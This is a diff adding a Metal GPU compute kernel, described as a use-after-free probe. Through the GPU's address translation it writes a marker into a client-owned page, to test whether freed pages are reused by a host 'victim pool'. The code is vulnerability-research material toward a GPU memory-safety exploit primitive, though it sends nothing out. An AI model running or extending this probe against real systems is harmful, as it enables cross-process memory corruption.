@@ -31,3 +31,35 @@ kernel void canary(device atomic_uint *h [[buffer(0)]],
     }
     atomic_store_explicit(&h[3], 1u, memory_order_relaxed);
 }
+
+/*
+ * Split gate/target UAF probe.
+ *
+ * g is the live app-group gate page (0 started, 1 go, 3 done, 4 timeout).
+ * t is the target page, owned only by the client. The host never maps it.
+ * After go the GPU writes the marker into t through the client's UAT
+ * translation; if t's pages were freed and reused by the host's victim pool,
+ * the marker shows up in that pool.
+ */
+kernel void uaf(device atomic_uint *g [[buffer(0)]],
+                device atomic_uint *t [[buffer(1)]],
+                constant uint &limit [[buffer(2)]],
+                uint tid [[thread_position_in_grid]]) {
+    if (tid != 0u) return;
+
+    atomic_store_explicit(&g[0], 0x11111111u, memory_order_relaxed);
+
+    uint i = 0u;
+    uint v = 0u;
+    do {
+        v = atomic_load_explicit(&g[1], memory_order_relaxed);
+        i++;
+    } while (v == 0u && i < limit);
+
+    if (v != 0u) {
+        atomic_store_explicit(&t[0], 0xdeadbeefu, memory_order_relaxed);
+        atomic_store_explicit(&g[3], 1u, memory_order_relaxed);
+    } else {
+        atomic_store_explicit(&g[4], 1u, memory_order_relaxed);
+    }
+}
